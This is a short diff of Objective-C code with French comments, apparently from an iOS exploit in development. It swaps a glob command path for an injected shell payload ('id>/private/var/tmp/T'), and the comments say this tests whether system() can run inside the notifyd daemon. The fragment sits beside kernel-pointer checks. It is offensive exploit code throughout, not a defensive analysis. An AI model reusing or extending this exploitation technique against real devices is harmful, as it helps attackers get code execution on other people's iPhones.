@@ -2195,7 +2195,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             // la commande : un motif glob que le shell de la cible developpe
             // vers /var/mobile/Containers/Data/Application/<UUID>/tmp/zq7
             // (29 octets, 4 qwords, au lieu de 91 octets et 12 qwords)
-            NSString *cmdPath = @"/var/mobile/*/*/*/*/tmp/zq7";
+            // v232 : experience discriminante, une charge utile sans
+            // fichier de l'app.  Si /private/var/tmp/T apparait, system()
+            // fonctionne dans notifyd et c'etait le motif glob qui
+            // n'etait pas developpe ; sinon system() y est refuse.
+            NSString *cmdPath = @"id>/private/var/tmp/T";
             NSError *werr = nil;
             BOOL wShort = [script writeToFile:scriptPath atomically:YES
                                       encoding:NSUTF8StringEncoding
